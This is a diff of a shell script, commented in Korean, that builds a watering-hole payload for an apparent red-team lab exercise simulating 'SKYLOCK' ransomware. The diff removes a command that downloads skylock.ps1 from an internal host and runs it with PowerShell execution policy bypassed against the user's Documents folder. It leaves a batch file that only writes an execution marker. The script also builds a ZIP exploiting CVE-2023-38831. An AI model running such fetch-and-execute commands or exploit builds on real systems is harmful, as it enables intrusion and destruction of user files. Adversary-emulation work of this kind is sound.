@@ -36,18 +36,14 @@ startxref
 %%EOF
 PDF
 
-# SKYLOCK 랜섬웨어 모사 페이로드 (리버스셸 없음, 암호화 없음 — S-06, S-08)
-# 거래처 VM은 랩 내부에서만 운영 (S-07)
+# 표식 전용 페이로드 (리버스셸 없음!)
 PAYLOAD="$BUILD_DIR/marker.cmd"
 cat > "$PAYLOAD" <<'BAT'
 @echo off
-REM 4단계 워터링홀 → SKYLOCK 랜섬웨어 모사 (S-06, S-08)
-REM 실제 암호화 없음. 확장자 변경 + 랜섬노트만.
+REM 4단계 워터링홀 — 실행 표식만 (리버스셸 없음, S-06)
 echo [STAGE4] Watering hole payload executed > "%TEMP%\skylogis_stage4_marker.txt"
 echo Timestamp: %DATE% %TIME% >> "%TEMP%\skylogis_stage4_marker.txt"
 echo User: %USERNAME% >> "%TEMP%\skylogis_stage4_marker.txt"
-curl -s http://10.30.10.20:8080/skylock.ps1 -o %TEMP%\skylock.ps1
-powershell -ExecutionPolicy Bypass -File %TEMP%\skylock.ps1 -TargetDir "%USERPROFILE%\Documents"
 BAT
 
 # CVE-2023-38831 ZIP 빌드 (2단계 빌더 재사용)
